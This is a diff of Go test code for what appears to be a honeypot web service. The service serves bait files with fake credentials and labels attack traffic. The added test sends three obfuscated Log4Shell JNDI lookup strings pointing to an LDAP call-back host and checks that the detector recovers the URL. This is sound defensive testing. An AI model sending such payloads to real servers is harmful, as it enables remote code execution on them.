@@ -99,7 +99,7 @@ func (b *browser) raw(in string) *reply {
 	log := &event.Memory{}
 	bus := event.NewBus("test", log)
 	c, server := net.Pipe()
-	_ = c.SetDeadline(time.Now().Add(10 * time.Second))
+	_ = c.SetDeadline(time.Now().Add(25 * time.Second)) // more than a command gets
 	sess := svc.NewSession(bus, "http", netip.MustParseAddrPort("198.51.100.7:40000"), b.port)
 	conn := svc.NewConn(server, sess, svc.DefaultLimits)
 	done := make(chan struct{})
@@ -246,9 +246,9 @@ func TestBaitAgrees(t *testing.T) {
 	// Another machine has other secrets: nothing worth stealing is a constant of the program.
 	d2 := *machine("another", true)
 	other := (&site{m: &d2, k: secretsOf(&d2), own: own{Files: "/x", Ping: []string{""}, Upload: []string{""}, Read: []string{""}}}).bait()
-	for p, f := range newSite(b.d).files {
+	for p, f := range newSite(b.d, false).files {
 		switch {
-		case p == "/robots.txt" || p == "/.env.example" || p == "/.aws/config" || p == "/.DS_Store", strings.HasPrefix(p, "/.git/"), !strings.Contains(string(f.body), k.DBPassword) && !strings.Contains(string(f.body), k.AWSSecret):
+		case p == "/robots.txt" || p == "/.aws/config" || p == "/.DS_Store", strings.HasPrefix(p, "/.git/"), !strings.Contains(string(f.body), k.DBPassword) && !strings.Contains(string(f.body), k.AWSSecret):
 			continue
 		}
 		if bytes.Equal(f.body, other[p].body) {
@@ -375,6 +375,11 @@ func TestLabels(t *testing.T) {
 	if l := r.of(attack); len(l) != 1 || fmt.Sprint(l[0].Data["urls"]) != "[ldap://198.51.100.9:1389/a]" {
 		t.Errorf("call-back address: %+v", l)
 	}
+	for _, hidden := range []string{"${${lower:j}ndi:${lower:l}dap://198.51.100.87/a}", "${${::-j}${::-n}di:${env:NOSUCH:-l}dap://198.51.100.87/a}", "${${upper:${lower:j}}ndi:ldap://198.51.100.87/a}"} {
+		if l := b.get("/", "X-Api-Version", hidden).of(attack); len(l) != 1 || fmt.Sprint(l[0].Data["urls"]) != "[ldap://198.51.100.87/a]" {
+			t.Errorf("%s: %+v", hidden, l)
+		}
+	}
 	if r := b.get("/", "User-Agent", "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36", "Accept", "text/html,application/xhtml+xml;q=0.9,*/*;q=0.8"); len(r.of(attack)) != 0 {
 		t.Errorf("an ordinary visit is an attack: %+v", r.of(attack))
 	}
@@ -419,9 +424,9 @@ func TestTLSAndChallenge(t *testing.T) {
 	defer wait()
 	defer func() { _ = c.Close() }()
 	s := tls.Client(c, &tls.Config{ServerName: "gpu.example.test", InsecureSkipVerify: true}) //nolint:gosec // its own certificate
-	_, err := io.WriteString(s, "GET /.git HTTP/1.1\r\nHost: gpu.example.test\r\nConnection: close\r\n\r\n")
+	_, err := io.WriteString(s, "GET /robots.txt HTTP/1.1\r\nHost: gpu.example.test\r\nConnection: close\r\n\r\n")
 	out, _ := io.ReadAll(s)
-	if err != nil || !strings.Contains(string(out), "Location: https://gpu.example.test/.git/\r\n") {
+	if err != nil || !strings.Contains(string(out), "User-agent: ") {
 		t.Errorf("over TLS: %v %q", err, out)
 	}
 }
@@ -462,7 +467,7 @@ func FuzzClean(f *testing.F) {
 		if ok && (c[0] != '/' || strings.Contains(c, "//") || slices.Contains(strings.Split(c, "/"), "..")) {
 			t.Errorf("%q became %q", p, c)
 		}
-		unescape(unescape(p))
+		httpx.Unescape(httpx.Unescape(p))
 		if from, to, ok := byteRange(rng, len(p)); ok && (from < 0 || from >= to || to > len(p)) {
 			t.Errorf("range %q of %d: %d-%d", rng, len(p), from, to)
 		}
